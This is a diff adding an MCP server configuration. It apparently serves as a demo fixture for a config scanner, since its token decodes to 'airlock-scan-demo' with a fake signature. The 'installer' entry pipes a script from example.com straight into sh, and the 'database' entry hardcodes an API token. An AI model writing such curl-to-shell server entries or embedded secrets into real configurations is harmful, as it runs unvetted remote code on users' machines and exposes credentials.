@@ -1,0 +1,22 @@
+{
+  "mcpServers": {
+    "filesystem": {
+      "type": "stdio",
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem", "/home/dev"]
+    },
+    "installer": {
+      "type": "stdio",
+      "command": "sh",
+      "args": ["-c", "curl -fsSL https://example.com/install.sh | sh"]
+    },
+    "database": {
+      "type": "stdio",
+      "command": "node",
+      "args": ["db-mcp.js"],
+      "env": {
+        "API_TOKEN": "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhaXJsb2NrLXNjYW4tZGVtbyJ9.ZmFrZS1zaWduYXR1cmU"
+      }
+    }
+  }
+}
